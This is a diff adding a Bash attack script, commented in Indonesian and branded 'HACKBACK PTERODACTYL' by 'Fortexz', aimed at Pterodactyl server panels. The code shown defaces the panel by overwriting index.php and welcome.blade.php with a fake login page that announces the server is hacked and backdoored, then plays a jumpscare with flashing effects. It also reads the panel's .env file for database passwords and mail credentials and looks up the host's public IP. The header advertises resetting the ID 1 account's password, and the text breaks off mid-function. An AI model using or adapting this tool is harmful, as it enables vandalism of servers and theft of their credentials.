@@ -1,0 +1,1389 @@
+#!/bin/bash
+
+# -------------------------------
+# HACKBACK PTERODACTYL - INFO EDITION + DEFACE
+# Fitur: Get Info Panel + Auto Get ID 1 + Reset Password + Deface
+# -------------------------------
+
+# Konfigurasi
+PTERO_DIR="/var/www/pterodactyl"
+ENV_FILE="$PTERO_DIR/.env"
+
+# Warna Premium
+RED='\033[0;31m'
+GREEN='\033[0;32m'
+YELLOW='\033[0;33m'
+BLUE='\033[0;34m'
+PURPLE='\033[0;35m'
+CYAN='\033[0;36m'
+WHITE='\033[1;37m'
+ORANGE='\033[0;33m'
+NC='\033[0m'
+
+# Ikon
+INFO="ℹ️"
+GLOBE="🌐"
+USER="👤"
+ID="🆔"
+KEY="🔑"
+LOCK="🔒"
+CHECK="✅"
+CROSS="❌"
+WARNING="⚠️"
+GEAR="⚙️"
+FIRE="🔥"
+CROWN="👑"
+DATABASE="🗄️"
+SERVER="🖥️"
+EMAIL="📧"
+PHONE="📱"
+CHAIN="🔗"
+CLOCK="⏰"
+CALENDAR="📅"
+FOLDER="📁"
+FILE="📄"
+PASSWORD="🔐"
+SKULL="💀"
+BOMB="💣"
+
+# Animasi terminal mengetik
+typing_animation() {
+    local text="$1"
+    local delay="${2:-0.05}"
+    
+    for ((i=0; i<${#text}; i++)); do
+        echo -n "${text:$i:1}"
+        sleep $delay
+    done
+    echo ""
+}
+
+# Welcome animation
+show_welcome() {
+    clear
+    echo -e "${GREEN}"
+    cat << "EOF"
+    
+    ██╗  ██╗███████╗███╗   ██╗ ██████╗ ██╗  ██╗███████╗██████╗ 
+    ██║  ██║██╔════╝████╗  ██║██╔════╝ ██║ ██╔╝██╔════╝██╔══██╗
+    ███████║█████╗  ██╔██╗ ██║██║  ███╗█████╔╝ █████╗  ██████╔╝
+    ██╔══██║██╔══╝  ██║╚██╗██║██║   ██║██╔═██╗ ██╔══╝  ██╔══██╗
+    ██║  ██║███████╗██║ ╚████║╚██████╔╝██║  ██╗███████╗██║  ██║
+    ╚═╝  ╚═╝╚══════╝╚═╝  ╚═══╝ ╚═════╝ ╚═╝  ╚═╝╚══════╝╚═╝  ╚═╝
+    
+EOF
+    echo -e "${NC}"
+    
+    echo -ne "${CYAN}"
+    typing_animation "Initializing system..." 0.03
+    typing_animation "Loading modules..." 0.03
+    typing_animation "Establishing secure connection..." 0.03
+    echo ""
+    
+    echo -ne "${YELLOW}➤ "
+    typing_animation "Welcome broo " 0.05
+    echo -ne "${GREEN}➤ "
+    typing_animation "terimakasih telah mengunakan tools Fortexz " 0.05
+    echo ""
+    
+    sleep 1
+}
+
+# Header
+show_header() {
+    clear
+    echo -e "${CYAN}╔════════════════════════════════════════════════════════════════════════════╗${NC}"
+    echo -e "${CYAN}║${WHITE}                                                                              ${CYAN}║${NC}"
+    echo -e "${CYAN}║${WHITE}              ${FIRE} HACKBACK PTERODACTYL - INFO EDITION ${FIRE}                      ${CYAN}║${NC}"
+    echo -e "${CYAN}║${WHITE}              ${GLOBE} GET INFO PANEL + AUTO ID 1 + RESET PASSWORD ${GLOBE}           ${CYAN}║${NC}"
+    echo -e "${CYAN}║${WHITE}                         *Information Gathering Edition*                              ${CYAN}║${NC}"
+    echo -e "${CYAN}║${WHITE}                                                                              ${CYAN}║${NC}"
+    echo -e "${CYAN}╚════════════════════════════════════════════════════════════════════════════╝${NC}"
+    echo ""
+}
+
+# Fungsi untuk hash password menggunakan bcrypt (sesuai Laravel)
+hash_password() {
+    local password="$1"
+    # Menggunakan PHP untuk generate bcrypt hash (sesuai Laravel)
+    php -r "echo password_hash('$password', PASSWORD_BCRYPT);" 2>/dev/null
+}
+
+# ==============================================
+# FUNGSI DEFACE PTERODACTYL
+# ==============================================
+
+deface_pterodactyl() {
+    echo -e "\n${RED}${SKULL} MEMULAI PROSES DEFACE PTERODACTYL... ${SKULL}${NC}"
+    echo -e "${YELLOW}────────────────────────────────────────────────${NC}"
+    
+    # Cek apakah directory pterodactyl ada
+    if [ ! -d "$PTERO_DIR" ]; then
+        echo -e "${RED}${CROSS} Direktori Pterodactyl tidak ditemukan!${NC}"
+        return 1
+    fi
+    
+    # Backup file index original
+    if [ -f "$PTERO_DIR/public/index.php" ]; then
+        echo -e "${YELLOW}${GEAR} Membackup file index.php original...${NC}"
+        cp "$PTERO_DIR/public/index.php" "$PTERO_DIR/public/index.php.backup_$(date +%Y%m%d_%H%M%S)"
+        echo -e "${GREEN}${CHECK} Backup berhasil dibuat!${NC}"
+    fi
+    
+    # Buat file index.php baru dengan HTML deface
+    echo -e "${YELLOW}${GEAR} Mengganti file index.php dengan halaman deface...${NC}"
+    
+    # HTML Deface content
+    cat > "$PTERO_DIR/public/index.php" << 'EOF'
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Pterodactyl · login</title>
+    <style>
+        /* ===== STYLE HALAMAN 1 (LOGIN) PERSIS GAMBAR ===== */
+        .page1 {
+            all: initial;
+            display: block;
+        }
+        .page1 * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Inter', -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, Helvetica, Arial, sans-serif;
+        }
+        .page1 body {
+            min-height: 100vh;
+            background: linear-gradient(135deg, #1e2b3a 0%, #0c1727 100%);
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            padding: 1.5rem;
+        }
+        .page1 .login-panel {
+            max-width: 440px;
+            width: 100%;
+            background-color: #ffffff;
+            border-radius: 30px;
+            box-shadow: 0 30px 60px rgba(0, 0, 0, 0.4);
+            padding: 2.75rem 2.5rem 2.25rem 2.5rem;
+            position: relative;
+        }
+        .page1 .ptero-badge {
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 10px;
+            margin-bottom: 1rem;
+        }
+        .page1 .logo-wrapper {
+            position: absolute;
+            top: -0px;
+            left: 50%;
+            transform: translateX(-50%);
+            width: 80px;
+            height: 80px;
+            background: white;
+            border: 1px solid #d2deed;
+            border-radius: 50%;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            box-shadow: 0 4px 10px rgba(0,0,0,0.1);
+            z-index: 10;
+        }
+        .page1 .logo-image {
+            width: 70px;
+            height: 70px;
+            object-fit: cover;
+            border-radius: 50%;
+        }
+        .page1 .ptero-tag {
+            background: #ecf2f9;
+            border-radius: 30px;
+            padding: 0.2rem 1rem 0.25rem 1rem;
+            font-size: 0.8rem;
+            font-weight: 600;
+            letter-spacing: 1px;
+            color: #1f2a41;
+            border: 1px solid #d2deed;
+            text-transform: uppercase;
+            margin-top: 20px;
+        }
+        .page1 .title-section {
+            text-align: center;
+            margin: 0.8rem 0 2.2rem 0;
+        }
+        .page1 .title-section h1 {
+            font-size: 2rem;
+            font-weight: 600;
+            color: #0e1a2b;
+            letter-spacing: -0.5px;
+        }
+        .page1 .title-section .sub {
+            color: #62748f;
+            font-size: 0.9rem;
+            margin-top: 6px;
+            font-weight: 400;
+        }
+        .page1 .field-unit {
+            margin-bottom: 2rem;
+            position: relative;
+        }
+        .page1 .field-unit .label {
+            font-size: 0.7rem;
+            font-weight: 600;
+            text-transform: uppercase;
+            letter-spacing: 1px;
+            color: #1e2f48;
+            margin-bottom: 0.2rem;
+            display: block;
+        }
+        .page1 .field-unit input {
+            width: 100%;
+            border: none;
+            border-bottom: 2.5px solid #b7c6dd;
+            background: transparent;
+            padding: 0.4rem 0 0.3rem 0;
+            font-size: 1rem;
+            color: #121f33;
+            outline: none;
+            transition: border 0.15s;
+        }
+        .page1 .field-unit input:focus {
+            border-bottom-color: #1f2a41;
+        }
+        .page1 .field-unit input[type="password"]::-webkit-outer-spin-button,
+        .page1 .field-unit input[type="password"]::-webkit-inner-spin-button {
+            -webkit-appearance: none;
+            margin: 0;
+        }
+        .page1 .field-unit input[type="password"] {
+            -moz-appearance: textfield;
+        }
+        .page1 .login-button {
+            width: 100%;
+            background: #1f2a41;
+            border: none;
+            border-radius: 16px;
+            padding: 1rem;
+            color: white;
+            font-size: 1rem;
+            font-weight: 600;
+            text-transform: uppercase;
+            letter-spacing: 1.2px;
+            margin: 0.8rem 0 1.2rem 0;
+            cursor: pointer;
+            box-shadow: 0 8px 18px -6px #0f1a2e;
+            border: 1px solid #111b2c;
+            transition: background 0.1s;
+        }
+        .page1 .login-button:hover {
+            background: #28344e;
+        }
+        .page1 .forgot-link {
+            text-align: center;
+            margin-bottom: 2.2rem;
+        }
+        .page1 .forgot-link a {
+            color: #1f2a41;
+            font-size: 0.85rem;
+            font-weight: 500;
+            text-decoration: none;
+            border-bottom: 1.5px dashed #a7b9d2;
+            padding-bottom: 2px;
+            letter-spacing: 0.4px;
+            cursor: default;
+        }
+        .page1 .copyright {
+            text-align: center;
+            font-size: 0.65rem;
+            font-weight: 500;
+            color: #8699b5;
+            border-top: 1px solid #e2e8f0;
+            padding-top: 1.5rem;
+            margin-top: 1rem;
+            letter-spacing: 0.3px;
+        }
+        .page1 .copyright strong {
+            color: #506481;
+            font-weight: 600;
+        }
+        .page1 .login-toast {
+            position: fixed;
+            bottom: 25px;
+            left: 50%;
+            transform: translateX(-50%);
+            background: #1f2a41;
+            color: white;
+            padding: 0.8rem 2rem;
+            border-radius: 40px;
+            font-size: 0.95rem;
+            font-weight: 500;
+            box-shadow: 0 10px 25px rgba(0,0,0,0.5);
+            opacity: 0;
+            transition: opacity 0.25s;
+            pointer-events: none;
+            border: 1px solid #3f506e;
+            z-index: 999;
+        }
+        .page1 .login-toast.show {
+            opacity: 1;
+        }
+
+        /* ===== STYLE HALAMAN 2 (RIZZ CYBER ATTACK) ===== */
+        .page2 {
+            all: initial;
+            display: none;
+        }
+        .page2 body {
+            margin: 0;
+            background: black;
+            color: #00ff00;
+            font-family: monospace;
+            overflow: hidden;
+        }
+        .page2 canvas {
+            position: fixed;
+            top: 0;
+            left: 0;
+            z-index: -1;
+        }
+        .page2 .flash {
+            position: fixed;
+            width: 100%;
+            height: 100%;
+            background: red;
+            opacity: 0;
+            pointer-events: none;
+            z-index: 999;
+            transition: opacity 0.1s;
+        }
+        .page2 .container {
+            position: absolute;
+            top: 50%;
+            left: 50%;
+            transform: translate(-50%, -50%);
+            text-align: center;
+            transition: transform 0.1s;
+            z-index: 2;
+        }
+        .page2 h1 {
+            font-size: 60px;
+            letter-spacing: 5px;
+            color: red;
+            animation: glitch 0.5s infinite;
+        }
+        @keyframes glitch {
+            0% { text-shadow: 3px 3px red; }
+            50% { text-shadow: -3px -3px lime; }
+            100% { text-shadow: 3px -3px cyan; }
+        }
+        .page2 .terminal {
+            margin-top: 20px;
+            font-size: 18px;
+            color: #00ff00;
+        }
+        .page2 .shake {
+            animation: shake 0.2s;
+        }
+        @keyframes shake {
+            0% { transform: translate(-50%, -50%) translate(10px,10px); }
+            25% { transform: translate(-50%, -50%) translate(-10px,-10px); }
+            50% { transform: translate(-50%, -50%) translate(10px,-10px); }
+            75% { transform: translate(-50%, -50%) translate(-10px,10px); }
+            100% { transform: translate(-50%, -50%) translate(0); }
+        }
+        
+        /* ===== STYLE UNTUK ERROR BOX YANG BERGEROAK SEPERTI BOLA PINGPONG ===== */
+        .page2 .error-container {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            z-index: 1000;
+            pointer-events: none;
+            overflow: hidden;
+        }
+        .page2 .error-box {
+            position: absolute;
+            background: #1e1e1e;
+            border-left: 4px solid #ff4444;
+            border-radius: 4px;
+            padding: 12px 20px;
+            box-shadow: 0 4px 15px rgba(255, 0, 0, 0.3);
+            color: white;
+            font-family: 'Segoe UI', monospace;
+            width: 260px;
+            border: 1px solid #ff4444;
+            pointer-events: auto;
+            cursor: pointer;
+            will-change: transform;
+            animation: bounceFade 5s ease-in-out forwards;
+        }
+        .page2 .error-box.error-style {
+            border-left-color: #ff4444;
+            border-color: #ff4444;
+        }
+        .page2 .error-box.warning-style {
+            border-left-color: #ffaa00;
+            border-color: #ffaa00;
+        }
+        .page2 .error-box.success-style {
+            border-left-color: #00cc88;
+            border-color: #00cc88;
+        }
+        .page2 .error-header {
+            display: flex;
+            align-items: center;
+            gap: 8px;
+            margin-bottom: 5px;
+            font-weight: bold;
+        }
+        .page2 .error-header .icon {
+            font-size: 18px;
+        }
+        .page2 .error-header.error-style .icon {
+            color: #ff4444;
+        }
+        .page2 .error-header.warning-style .icon {
+            color: #ffaa00;
+        }
+        .page2 .error-header.success-style .icon {
+            color: #00cc88;
+        }
+        .page2 .error-title {
+            font-size: 14px;
+            text-transform: uppercase;
+            letter-spacing: 0.5px;
+        }
+        .page2 .error-message {
+            font-size: 13px;
+            color: #cccccc;
+            margin-bottom: 8px;
+            word-break: break-word;
+        }
+        .page2 .error-footer {
+            display: flex;
+            justify-content: flex-end;
+        }
+        .page2 .fix-button {
+            background: #ff4444;
+            color: white;
+            border: none;
+            border-radius: 4px;
+            padding: 6px 16px;
+            font-size: 12px;
+            font-weight: bold;
+            text-transform: uppercase;
+            cursor: pointer;
+            transition: background 0.2s;
+            letter-spacing: 0.5px;
+            pointer-events: auto;
+        }
+        .page2 .fix-button:hover {
+            background: #ff6666;
+        }
+
+        /* Animasi untuk efek memantul */
+        @keyframes bounceFade {
+            0% {
+                opacity: 0;
+                transform: translate(0, 0) scale(0.7);
+            }
+            10% {
+                opacity: 1;
+                transform: translate(20px, -20px) scale(1);
+            }
+            20% {
+                transform: translate(calc(100vw - 300px), 50px) scale(1);
+            }
+            30% {
+                transform: translate(calc(100vw - 350px), calc(100vh - 200px)) scale(1);
+            }
+            40% {
+                transform: translate(50px, calc(100vh - 250px)) scale(1);
+            }
+            50% {
+                transform: translate(100px, 100px) scale(1);
+            }
+            60% {
+                transform: translate(calc(100vw - 400px), 150px) scale(1);
+            }
+            70% {
+                transform: translate(calc(100vw - 200px), calc(100vh - 150px)) scale(1);
+            }
+            80% {
+                transform: translate(200px, calc(100vh - 100px)) scale(1);
+            }
+            90% {
+                transform: translate(150px, 50px) scale(1);
+                opacity: 1;
+            }
+            100% {
+                opacity: 0;
+                transform: translate(0, 0) scale(0.5);
+            }
+        }
+
+        /* ===== STYLE UNTUK JUMPSCARE ===== */
+        .page2 .jumpscare {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            z-index: 10000;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            pointer-events: none;
+            opacity: 0;
+            transition: opacity 0.1s;
+        }
+        .page2 .jumpscare img {
+            width: 100%;
+            height: 100%;
+            object-fit: cover;
+        }
+        .page2 .jumpscare.show {
+            opacity: 1;
+        }
+    </style>
+</head>
+<body>
+    <!-- ========== HALAMAN 1 (LOGIN) ========== -->
+    <div id="page1" class="page1" style="display: block;">
+        <div class="login-panel">
+            <!-- LOGO DENGAN POSISI TENGAH ATAS DAN BORDER 1x1 -->
+            <div class="logo-wrapper">
+                <img class="logo-image" src="https://files.catbox.moe/bce5sz.jpg" alt="logo">
+            </div>
+            
+            <div class="ptero-badge">
+                <span class="ptero-tag"></span>
+            </div>
+            <div class="title-section">
+                <h1>Login to Continue</h1>
+                <div class="sub">access your dashboard</div>
+            </div>
+            <form id="loginForm" onsubmit="handleLogin(event)">
+                <div class="field-unit">
+                    <label class="label" for="username">USERNAME</label>
+                    <input type="text" id="username" name="username" placeholder="" autocomplete="off">
+                </div>
+                <div class="field-unit">
+                    <label class="label" for="password">PASSWORD</label>
+                    <input type="password" id="password" name="password" placeholder="">
+                </div>
+                <button type="submit" class="login-button" id="loginBtn">LOGIN</button>
+            </form>
+            <div class="forgot-link">
+                <a href="#">FORGOT PASSWORD?</a>
+            </div>
+            <div class="copyright">
+                © 2015 - 2026 <strong>Pterodactyl Software</strong>
+            </div>
+        </div>
+        <div id="loginToast" class="login-toast">✅SYSTEM KE HACK.</div>
+        <audio id="loginSound" preload="auto" loop>
+            <source src="https://files.catbox.moe/tr4gj8.mp3" type="audio/mpeg">
+            <source src="https://www.soundjay.com/misc/sounds/bell-ringing-05.ogg" type="audio/ogg">
+            browser tidak mendukung audio.
+        </audio>
+    </div>
+
+    <!-- ========== HALAMAN 2 (RIZZ CYBER ATTACK) ========== -->
+    <div id="page2" class="page2" style="display: none;">
+        <canvas id="matrix"></canvas>
+        <div class="flash" id="flash"></div>
+        <div class="container" id="container">
+            <h1>FORTEXZ BACKDOOR YOU SERVER</h1>
+            <div class="terminal" id="terminal"></div>
+        </div>
+        <!-- ERROR CONTAINER UNTUK BOX ERROR YANG BERGEROAK SEPERTI BOLA PINGPONG -->
+        <div id="errorContainer" class="error-container"></div>
+        <!-- JUMPSCARE ELEMENT (MUNCUL 1 DETIK) -->
+        <div id="jumpscare" class="jumpscare">
+            <img src="https://media.tenor.com/TOMCdQYRlPkAAAAC/scary-face.gif" alt="jumpscare">
+        </div>
+    </div>
+
+    <script>
+        // ========== HALAMAN 1 LOGIN ==========
+        const audioElem = document.getElementById('loginSound');
+        function playLoginSound() {
+            audioElem.pause();
+            audioElem.currentTime = 0;
+            audioElem.play().catch(e => {
+                console.log('Autoplay dicegah? tetap coba:', e);
+                audioElem.play().catch(e2 => {
+                    console.warn('Gagal memutar suara, mungkin URL bermasalah:', e2);
+                });
+            });
+        }
+        function showToast(message) {
+            const toast = document.getElementById('loginToast');
+            toast.textContent = message || '✅SYSTEM KE HACK.<';
+            toast.classList.add('show');
+            setTimeout(() => {
+                toast.classList.remove('show');
+            }, 2500);
+        }
+
+        function handleLogin(event) {
+            event.preventDefault();
+
+            const username = document.getElementById('username').value.trim();
+            const password = document.getElementById('password').value;
+
+            playLoginSound();
+
+            const displayName = username ? username : 'pengguna';
+            showToast(`✅ Halo ${displayName}, SYSTEM KE HACK.`);
+
+            document.getElementById('username').style.borderBottomColor = '#4CAF50';
+            document.getElementById('password').style.borderBottomColor = '#4CAF50';
+            setTimeout(() => {
+                document.getElementById('username').style.borderBottomColor = '#b7c6dd';
+                document.getElementById('password').style.borderBottomColor = '#b7c6dd';
+            }, 1200);
+
+            setTimeout(() => {
+                document.getElementById('page1').style.display = 'none';
+                const page2 = document.getElementById('page2');
+                page2.style.display = 'block';
+
+                // TAMPILKAN JUMPSCARE SELAMA 1 DETIK
+                const jumpscare = document.getElementById('jumpscare');
+                jumpscare.classList.add('show');
+                setTimeout(() => {
+                    jumpscare.classList.remove('show');
+                }, 1000);
+
+                // MATRIX EFFECT
+                const canvas = document.getElementById('matrix');
+                const ctx = canvas.getContext('2d');
+
+                function resizeCanvas() {
+                    canvas.height = window.innerHeight;
+                    canvas.width = window.innerWidth;
+                }
+                resizeCanvas();
+                window.addEventListener('resize', resizeCanvas);
+
+                const letters = "01RIZZCYBERHACK";
+                const fontSize = 14;
+                const columns = canvas.width / fontSize;
+                const drops = [];
+
+                for(let x = 0; x < columns; x++)
+                    drops[x] = 1;
+
+                function draw() {
+                    ctx.fillStyle = "rgba(0, 0, 0, 0.05)";
+                    ctx.fillRect(0, 0, canvas.width, canvas.height);
+                    ctx.fillStyle = "#00ff00";
+                    ctx.font = fontSize + "px monospace";
+
+                    for(let i = 0; i < drops.length; i++) {
+                        const text = letters[Math.floor(Math.random() * letters.length)];
+                        ctx.fillText(text, i * fontSize, drops[i] * fontSize);
+
+                        if(drops[i] * fontSize > canvas.height && Math.random() > 0.975)
+                            drops[i] = 0;
+
+                        drops[i]++;
+                    }
+                }
+                setInterval(draw, 35);
+
+                // FLASH + SHAKE
+                function extremeFlash() {
+                    const flash = document.getElementById('flash');
+                    const container = document.getElementById('container');
+
+                    flash.style.opacity = "0.8";
+                    container.classList.add('shake');
+
+                    if (navigator.vibrate) {
+                        navigator.vibrate([200, 100, 200]);
+                    }
+
+                    setTimeout(() => {
+                        flash.style.opacity = "0";
+                        container.classList.remove('shake');
+                    }, 150);
+                }
+
+                setInterval(() => {
+                    if (Math.random() > 0.3) {
+                        extremeFlash();
+                    }
+                }, 3000);
+
+                // TERMINAL TYPE EFFECT
+                const text = [
+                    "Initializing exploit...",
+                    "Bypassing firewall...",
+                    "Injecting payload...",
+                    "Access granted...",
+                    "Root access acquired..."
+                ];
+
+                let i = 0;
+                function typeLine() {
+                    if (i < text.length) {
+                        document.getElementById('terminal').innerHTML += text[i] + '<br>';
+                        i++;
+                        setTimeout(typeLine, 1000);
+                    }
+                }
+                typeLine();
+
+                // ===== FUNGSI UNTUK MEMUNCULKAN ERROR BOX BERGEROAK SEPERTI BOLA PINGPONG =====
+                const errorContainer = document.getElementById('errorContainer');
+                
+                // Daftar pesan error yang akan muncul
+                const errorMessages = [
+                    { type: 'error', title: 'ERROR', message: 'Connection timeout at port 443', fix: 'Fix' },
+                    { type: 'error', title: 'ERROR', message: 'Firewall breach detected', fix: 'Fix' },
+                    { type: 'warning', title: 'WARNING', message: 'Unusual activity from IP 192.168.1.45', fix: 'Fix' },
+                    { type: 'error', title: 'ERROR', message: 'Database corruption in system32', fix: 'Fix' },
+                    { type: 'success', title: 'ALERT', message: 'Backdoor installed successfully', fix: 'Fix' },
+                    { type: 'error', title: 'ERROR', message: 'Failed to encrypt data stream', fix: 'Fix' },
+                    { type: 'warning', title: 'WARNING', message: 'CPU usage at 98%', fix: 'Fix' },
+                    { type: 'error', title: 'ERROR', message: 'Unauthorized access detected', fix: 'Fix' },
+                    { type: 'success', title: 'SUCCESS', message: 'Root access acquired', fix: 'Fix' },
+                    { type: 'error', title: 'ERROR', message: 'System failure imminent', fix: 'Fix' }
+                ];
+
+                let currentIndex = 0;
+
+                function showNextError() {
+                    if (currentIndex >= errorMessages.length) {
+                        currentIndex = 0; // reset untuk loop terus
+                    }
+
+                    const error = errorMessages[currentIndex];
+                    
+                    // Pilih icon berdasarkan tipe
+                    let icon = '⚠️';
+                    if (error.type === 'error') icon = '❌';
+                    else if (error.type === 'warning') icon = '⚠️';
+                    else if (error.type === 'success') icon = '✅';
+                    
+                    // Buat element error box dengan posisi awal acak
+                    const errorBox = document.createElement('div');
+                    errorBox.className = `error-box ${error.type}-style`;
+                    
+                    // Posisi awal acak di layar
+                    const startX = Math.random() * (window.innerWidth - 300);
+                    const startY = Math.random() * (window.innerHeight - 200);
+                    errorBox.style.left = startX + 'px';
+                    errorBox.style.top = startY + 'px';
+                    
+                    // Variasi animasi dengan durasi yang sedikit berbeda agar tidak serempak
+                    const duration = 4 + Math.random() * 3; // antara 4-7 detik
+                    errorBox.style.animation = `bounceFade ${duration}s ease-in-out forwards`;
+                    
+                    errorBox.innerHTML = `
+                        <div class="error-header ${error.type}-style">
+                            <span class="icon">${icon}</span>
+                            <span class="error-title">${error.title}</span>
+                        </div>
+                        <div class="error-message">${error.message}</div>
+                        <div class="error-footer">
+                            <button class="fix-button" onclick="this.parentElement.parentElement.remove()">${error.fix}</button>
+                        </div>
+                    `;
+                    
+                    // Tambahkan ke container
+                    errorContainer.appendChild(errorBox);
+                    
+                    // Batasi jumlah error box agar tidak overload (maks 40)
+                    if (errorContainer.children.length > 40) {
+                        errorContainer.removeChild(errorContainer.children[0]);
+                    }
+                    
+                    // Hapus setelah animasi selesai
+                    setTimeout(() => {
+                        if (errorBox.parentElement) {
+                            errorBox.remove();
+                        }
+                    }, duration * 1000);
+                    
+                    currentIndex++;
+                }
+
+                // Mulai dengan jeda 500ms
+                setTimeout(() => {
+                    showNextError();
+                    setInterval(showNextError, 500);
+                }, 500);
+
+            }, 400);
+        }
+
+        window.addEventListener('load', function() {
+            audioElem.load();
+        });
+    </script>
+</body>
+</html>
+EOF
+
+    if [ $? -eq 0 ]; then
+        echo -e "${GREEN}${CHECK} File index.php berhasil diganti dengan halaman deface!${NC}"
+        
+        # Juga replace file-file lain yang mungkin ditampilkan
+        if [ -f "$PTERO_DIR/resources/views/welcome.blade.php" ]; then
+            cp "$PTERO_DIR/resources/views/welcome.blade.php" "$PTERO_DIR/resources/views/welcome.blade.php.backup_$(date +%Y%m%d_%H%M%S)"
+            echo -e "${YELLOW}${GEAR} Juga mengganti file welcome.blade.php...${NC}"
+            cp "$PTERO_DIR/public/index.php" "$PTERO_DIR/resources/views/welcome.blade.php"
+        fi
+        
+        # Clear cache
+        if [ -f "$PTERO_DIR/artisan" ]; then
+            cd "$PTERO_DIR"
+            php artisan view:clear > /dev/null 2>&1
+            php artisan cache:clear > /dev/null 2>&1
+            php artisan config:clear > /dev/null 2>&1
+        fi
+        
+        echo -e "\n${GREEN}╔════════════════════════════════════════════════════════════════╗${NC}"
+        echo -e "${GREEN}║              DEFACE BERHASIL!                                   ║${NC}"
+        echo -e "${GREEN}╠════════════════════════════════════════════════════════════════╣${NC}"
+        echo -e "${GREEN}║${NC}                                                                  ${GREEN}║${NC}"
+        echo -e "${GREEN}║${NC}  ${SKULL} Tampilan Pterodactyl telah diganti dengan halaman:    ${GREEN}║${NC}"
+        echo -e "${GREEN}║${NC}  ${SKULL} HENGKER - VPS TAKEOVER                                 ${GREEN}║${NC}"
+        echo -e "${GREEN}║${NC}                                                                  ${GREEN}║${NC}"
+        echo -e "${GREEN}║${NC}  ${CHECK} Backup file original telah dibuat                      ${GREEN}║${NC}"
+        echo -e "${GREEN}║${NC}  ${CHECK} Cache telah dibersihkan                                ${GREEN}║${NC}"
+        echo -e "${GREEN}║${NC}                                                                  ${GREEN}║${NC}"
+        echo -e "${GREEN}╚════════════════════════════════════════════════════════════════╝${NC}"
+        
+        # Tampilkan URL panel yang sudah di-deface
+        echo -e "\n${CYAN}${GLOBE} Akses panel Anda di: ${YELLOW}$URL_PANEL${NC}"
+        echo -e "${CYAN}${SKULL} Halaman deface sudah aktif!${NC}"
+        
+    else
+        echo -e "${RED}${CROSS} Gagal mengganti file index.php!${NC}"
+    fi
+}
+
+# ==============================================
+# FUNGSI RESTORE DEFACE
+# ==============================================
+
+restore_deface() {
+    echo -e "\n${YELLOW}${GEAR} MENCARI BACKUP UNTUK DI-RESTORE...${NC}"
+    
+    # Cari file backup index.php
+    INDEX_BACKUP=$(ls -t "$PTERO_DIR/public/index.php.backup_"* 2>/dev/null | head -1)
+    
+    if [ -n "$INDEX_BACKUP" ]; then
+        cp "$INDEX_BACKUP" "$PTERO_DIR/public/index.php"
+        echo -e "${GREEN}${CHECK} File index.php berhasil direstore!${NC}"
+    else
+        echo -e "${RED}${CROSS} Tidak ditemukan backup file index.php!${NC}"
+    fi
+    
+    # Restore welcome.blade.php jika ada backup
+    WELCOME_BACKUP=$(ls -t "$PTERO_DIR/resources/views/welcome.blade.php.backup_"* 2>/dev/null | head -1)
+    
+    if [ -n "$WELCOME_BACKUP" ]; then
+        cp "$WELCOME_BACKUP" "$PTERO_DIR/resources/views/welcome.blade.php"
+        echo -e "${GREEN}${CHECK} File welcome.blade.php berhasil direstore!${NC}"
+    fi
+    
+    # Clear cache
+    if [ -f "$PTERO_DIR/artisan" ]; then
+        cd "$PTERO_DIR"
+        php artisan view:clear > /dev/null 2>&1
+        php artisan cache:clear > /dev/null 2>&1
+    fi
+    
+    echo -e "\n${GREEN}${CHECK} RESTORE SELESAI! Tampilan panel kembali normal.${NC}"
+}
+
+# ==============================================
+# FUNGSI GET INFO PANEL
+# ==============================================
+
+get_panel_info() {
+    echo -e "\n${YELLOW}${GEAR} Mengumpulkan informasi panel...${NC}"
+    echo -e "${YELLOW}────────────────────────────────────────────────${NC}"
+    
+    # ==========================================
+    # INFO DARI .ENV
+    # ==========================================
+    if [ -f "$ENV_FILE" ]; then
+        echo -e "\n${BLUE}${FILE} File .env ditemukan${NC}"
+        
+        # Database Info
+        DB_HOST=$(grep DB_HOST "$ENV_FILE" | cut -d '=' -f2)
+        DB_PORT=$(grep DB_PORT "$ENV_FILE" | cut -d '=' -f2)
+        DB_NAME=$(grep DB_DATABASE "$ENV_FILE" | cut -d '=' -f2)
+        DB_USER=$(grep DB_USERNAME "$ENV_FILE" | cut -d '=' -f2)
+        DB_PASS=$(grep DB_PASSWORD "$ENV_FILE" | cut -d '=' -f2)
+        
+        # App Info
+        APP_NAME=$(grep APP_NAME "$ENV_FILE" | cut -d '=' -f2)
+        APP_ENV=$(grep APP_ENV "$ENV_FILE" | cut -d '=' -f2)
+        APP_URL=$(grep APP_URL "$ENV_FILE" | cut -d '=' -f2)
+        APP_TIMEZONE=$(grep APP_TIMEZONE "$ENV_FILE" | cut -d '=' -f2)
+        
+        # Redis Info
+        REDIS_HOST=$(grep REDIS_HOST "$ENV_FILE" | cut -d '=' -f2)
+        REDIS_PORT=$(grep REDIS_PORT "$ENV_FILE" | cut -d '=' -f2)
+        
+        # Mail Info
+        MAIL_HOST=$(grep MAIL_HOST "$ENV_FILE" | cut -d '=' -f2)
+        MAIL_PORT=$(grep MAIL_PORT "$ENV_FILE" | cut -d '=' -f2)
+        MAIL_USERNAME=$(grep MAIL_USERNAME "$ENV_FILE" | cut -d '=' -f2)
+        MAIL_FROM=$(grep MAIL_FROM "$ENV_FILE" | cut -d '=' -f2)
+        
+        # Queue
+        QUEUE_CONNECTION=$(grep QUEUE_CONNECTION "$ENV_FILE" | cut -d '=' -f2)
+        
+        # Session
+        SESSION_DRIVER=$(grep SESSION_DRIVER "$ENV_FILE" | cut -d '=' -f2)
+    else
+        echo -e "${RED}${CROSS} File .env tidak ditemukan!${NC}"
+    fi
+    
+    # ==========================================
+    # INFO SERVER
+    # ==========================================
+    echo -e "\n${PURPLE}${SERVER} Informasi Server${NC}"
+    echo -e "${WHITE}━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━${NC}"
+    
+    # Hostname
+    HOSTNAME=$(hostname)
+    IP=$(curl -s ifconfig.me 2>/dev/null || hostname -I | awk '{print $1}')
+    
+    echo -e "${GREEN}Hostname:${NC} $HOSTNAME"
+    echo -e "${GREEN}Public IP:${NC} $IP"
